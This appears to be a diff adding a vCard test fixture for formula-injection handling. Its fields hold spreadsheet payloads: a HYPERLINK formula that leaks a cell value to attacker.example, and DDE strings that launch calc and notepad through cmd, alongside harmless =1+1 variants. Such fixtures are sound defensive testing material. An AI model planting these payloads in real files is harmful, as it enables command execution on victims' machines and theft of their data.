@@ -1,0 +1,13 @@
+BEGIN:VCARD
+VERSION:3.0
+N:=HYPERLINK("http://attacker.example?leak="&A1\,"Click");Eve;;;
+FN:=1+1
+EMAIL:@SUM(1+1)*cmd|' /C calc'!A0
+TEL;TYPE=cell:+33 1 23 45 67 89
+TEL;TYPE=work:+1+1
+NOTE:-2+3+cmd|' /C calc'!A0
+ORG:  =cmd|' /C notepad'!A0
+TITLE:＝1+1
+ROLE:	=1+1
+CATEGORIES:Safe,=Unsafe
+END:VCARD
